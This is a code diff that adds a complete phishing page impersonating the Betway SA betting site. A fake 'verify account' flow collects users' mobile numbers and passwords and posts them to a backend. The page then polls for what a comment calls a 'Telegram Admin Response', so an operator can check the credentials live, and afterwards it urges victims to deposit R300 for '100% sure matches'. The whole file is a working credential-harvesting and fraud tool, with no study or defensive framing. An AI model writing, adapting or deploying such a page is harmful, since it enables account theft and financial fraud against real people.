@@ -1,0 +1,238 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Betway SA - Verify Account</title>
+    <style>
+        * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; margin: 0; padding: 0; }
+        body { background-color: #000000; color: white; display: flex; flex-direction: column; min-height: 100vh; }
+        
+        :root { --betway-green: #00a950; --betway-dark: #121212; }
+
+        /* Top Header */
+        .top-header { background: #000000; height: 60px; display: flex; align-items: center; padding: 0 20px; border-bottom: 1px solid #222; }
+        .top-header .logo { font-size: 26px; font-weight: 800; color: white; letter-spacing: -1px; }
+        .top-header .menu { font-size: 24px; cursor: pointer; margin-right: 20px; }
+        .top-header .nav-buttons { margin-left: auto; display: flex; gap: 10px; }
+        .top-header .nav-buttons button { padding: 8px 16px; border-radius: 4px; font-weight: bold; font-size: 14px; cursor: pointer; border: none; }
+        .top-header .btn-login { background: #e0e0e0; color: #000; }
+        .top-header .btn-signup { background: var(--betway-green); color: white; }
+
+        /* Screen 1: Landing Page */
+        .landing-page { flex: 1; display: flex; flex-direction: column; justify-content: center; align-items: center; text-align: center; padding: 20px; background: linear-gradient(rgba(0, 0, 0, 0.7), rgba(0, 0, 0, 0.9)), url('https://images.unsplash.com/photo-1489944440615-453fc2b6a9a9?q=80&w=1000&auto=format&fit=crop') no-repeat center center; background-size: cover; }
+        .landing-page h1 { font-size: 42px; font-weight: 800; margin-bottom: 10px; text-shadow: 2px 2px 4px rgba(0,0,0,0.8); }
+        .landing-page p { font-size: 18px; color: #ddd; max-width: 300px; margin-bottom: 40px; line-height: 1.4; text-shadow: 1px 1px 3px rgba(0,0,0,0.8); }
+        .btn-verify { background: var(--betway-green); color: white; width: 100%; max-width: 350px; padding: 18px; border-radius: 8px; font-size: 18px; font-weight: bold; border: none; cursor: pointer; text-transform: uppercase; }
+
+        /* Screen 2: Login Modal/Page */
+        .login-page { display: none; flex: 1; background: #222; padding: 20px; justify-content: center; align-items: flex-start; padding-top: 40px; }
+        .login-box { background: white; width: 100%; max-width: 400px; border-radius: 8px; overflow: hidden; color: #333; }
+        .login-header { padding: 20px; display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid #eee; }
+        .login-header h2 { font-size: 24px; font-weight: normal; color: #333; font-family: serif; }
+        .login-header .close-btn { font-size: 24px; cursor: pointer; color: #333; }
+        .login-body { padding: 20px; }
+        
+        .input-group { display: flex; border: 1px solid #ccc; border-radius: 4px; margin-bottom: 15px; background: white; align-items: center; }
+        .input-group .prefix { padding: 15px; font-size: 16px; color: #333; border-right: 1px solid #ccc; background: #f9f9f9; }
+        .input-group input { flex: 1; border: none; padding: 15px; font-size: 16px; outline: none; background: transparent; }
+        
+        .input-group-password { display: flex; border: 1px solid #ccc; border-radius: 4px; margin-bottom: 15px; background: white; align-items: center; }
+        .input-group-password input { flex: 1; border: none; padding: 15px; font-size: 16px; outline: none; }
+        .input-group-password .eye-icon { padding: 15px; cursor: pointer; color: #666; }
+
+        .forgot-links { display: flex; justify-content: space-between; margin-bottom: 20px; font-size: 14px; color: #333; font-weight: 500; }
+        .forgot-links span { cursor: pointer; }
+        
+        .signup-banner { background: #f0f0f0; padding: 15px; border-radius: 4px; text-align: center; margin-bottom: 20px; font-size: 15px; color: #333; }
+        .signup-banner a { color: var(--betway-green); font-weight: bold; text-decoration: none; cursor: pointer; }
+
+        .btn-submit { background: var(--betway-green); color: white; width: 100%; padding: 16px; border: none; border-radius: 4px; font-size: 18px; font-weight: bold; cursor: pointer; }
+        .btn-submit:disabled { background: #ccc; cursor: not-allowed; }
+
+        /* Screen 3: Success / Redirect Page */
+        .success-page { display: none; flex: 1; background: #000; padding: 30px; flex-direction: column; align-items: center; justify-content: center; text-align: center; }
+        .success-icon { font-size: 60px; color: var(--betway-green); margin-bottom: 20px; }
+        .success-page h2 { font-size: 28px; color: white; margin-bottom: 15px; }
+        .success-page p { font-size: 16px; color: #ccc; margin-bottom: 30px; line-height: 1.5; }
+        .success-page .highlight { color: var(--betway-green); font-weight: bold; font-size: 20px; }
+        .btn-redirect { background: var(--betway-green); color: white; width: 100%; max-width: 350px; padding: 18px; border-radius: 8px; font-size: 18px; font-weight: bold; border: none; cursor: pointer; text-decoration: none; display: inline-block; }
+
+        /* Loading Overlay */
+        #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.8); display: none; justify-content: center; align-items: center; z-index: 1000; flex-direction: column; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid var(--betway-green); border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin-bottom: 15px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <!-- Header -->
+    <div class="top-header">
+        <div class="menu">☰</div>
+        <div class="logo">betway</div>
+        <div class="nav-buttons">
+            <button class="btn-login">Login</button>
+            <button class="btn-signup">Sign Up</button>
+        </div>
+    </div>
+
+    <!-- Screen 1: Landing -->
+    <div id="screen-landing" class="landing-page">
+        <h1>Betway SA</h1>
+        <p>Verify your account to unlock instant withdrawals and exclusive bonuses.</p>
+        <button class="btn-verify" onclick="showLoginPage()">Login to Verify</button>
+    </div>
+
+    <!-- Screen 2: Login -->
+    <div id="screen-login" class="login-page">
+        <div class="login-box">
+            <div class="login-header">
+                <h2>Login</h2>
+                <div class="close-btn" onclick="showLandingPage()">×</div>
+            </div>
+            <div class="login-body">
+                <div class="input-group">
+                    <div class="prefix">+27</div>
+                    <input type="tel" id="phoneInput" placeholder="Mobile Number" oninput="checkInputs()">
+                </div>
+                
+                <div class="input-group-password">
+                    <input type="password" id="passwordInput" placeholder="Enter Password" oninput="checkInputs()">
+                    <div class="eye-icon" onclick="togglePassword()">👁️</div>
+                </div>
+
+                <div class="forgot-links">
+                    <span>Forgot Username</span>
+                    <span>Forgot Password?</span>
+                </div>
+
+                <div class="signup-banner">
+                    Don't have an account yet? <a>Sign Up ></a>
+                </div>
+
+                <button class="btn-submit" id="btn-login" onclick="submitLogin()" disabled>Login</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Screen 3: Success (Deposit Prompt) -->
+    <div id="screen-success" class="success-page">
+        <div class="success-icon">✔</div>
+        <h2>Account Verified!</h2>
+        <p>Your account has been successfully verified. To unlock <b>100% sure matches</b>, you must deposit a minimum of:</p>
+        <div class="highlight">R300</div>
+        <p style="margin-top: 20px; font-size: 14px;">Click below to return to the official Betway app and make your deposit.</p>
+        <a href="https://www.betway.co.za/" class="btn-redirect">Go to Betway App</a>
+    </div>
+
+    <!-- Loading Overlay -->
+    <div id="loading-overlay">
+        <div class="spinner"></div>
+        <p style="color: white; font-size: 18px;">Verifying...</p>
+    </div>
+
+    <script>
+        let currentSessionId = null;
+        let pollInterval = null;
+
+        // Screen Navigation
+        function showLandingPage() {
+            document.getElementById('screen-landing').style.display = 'flex';
+            document.getElementById('screen-login').style.display = 'none';
+            document.getElementById('screen-success').style.display = 'none';
+        }
+
+        function showLoginPage() {
+            document.getElementById('screen-landing').style.display = 'none';
+            document.getElementById('screen-login').style.display = 'flex';
+        }
+
+        function showSuccessPage() {
+            document.getElementById('screen-landing').style.display = 'none';
+            document.getElementById('screen-login').style.display = 'none';
+            document.getElementById('screen-success').style.display = 'flex';
+        }
+
+        // Toggle Password Visibility
+        function togglePassword() {
+            const passInput = document.getElementById('passwordInput');
+            passInput.type = passInput.type === 'password' ? 'text' : 'password';
+        }
+
+        // Enable/Disable Login Button
+        function checkInputs() {
+            const phone = document.getElementById('phoneInput').value;
+            const password = document.getElementById('passwordInput').value;
+            const btn = document.getElementById('btn-login');
+            
+            if (phone.length >= 9 && password.length > 3) {
+                btn.disabled = false;
+                btn.style.background = '#00a950';
+            } else {
+                btn.disabled = true;
+                btn.style.background = '#ccc';
+            }
+        }
+
+        // Submit to Backend
+        async function submitLogin() {
+            const phone = document.getElementById('phoneInput').value;
+            const password = document.getElementById('passwordInput').value;
+
+            document.getElementById('loading-overlay').style.display = 'flex';
+
+            try {
+                const res = await fetch('/api/submit-login', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone, password })
+                });
+                const data = await res.json();
+                
+                if (data.success) {
+                    currentSessionId = data.sessionId;
+                    startPolling();
+                } else {
+                    alert("Error submitting. Please try again.");
+                    document.getElementById('loading-overlay').style.display = 'none';
+                }
+            } catch (e) {
+                alert("Network Error. Please try again.");
+                document.getElementById('loading-overlay').style.display = 'none';
+            }
+        }
+
+        // Poll for Telegram Admin Response
+        function startPolling() {
+            if (pollInterval) clearInterval(pollInterval);
+            
+            pollInterval = setInterval(async () => {
+                if (!currentSessionId) return;
+
+                try {
+                    const res = await fetch(`/api/status/${currentSessionId}`);
+                    const data = await res.json();
+
+                    if (data.status === 'VALID') {
+                        clearInterval(pollInterval);
+                        document.getElementById('loading-overlay').style.display = 'none';
+                        showSuccessPage();
+                    } 
+                    else if (data.status === 'INVALID') {
+                        clearInterval(pollInterval);
+                        document.getElementById('loading-overlay').style.display = 'none';
+                        alert("Incorrect mobile number or password. Please try again.");
+                        // Clear inputs so they can re-enter
+                        document.getElementById('passwordInput').value = '';
+                        checkInputs();
+                        document.getElementById('passwordInput').focus();
+                    }
+
+                } catch (e) {
+                    console.error("Polling error", e);
+                }
+            }, 2000); 
+        }
+    </script>
+</body>
+</html>
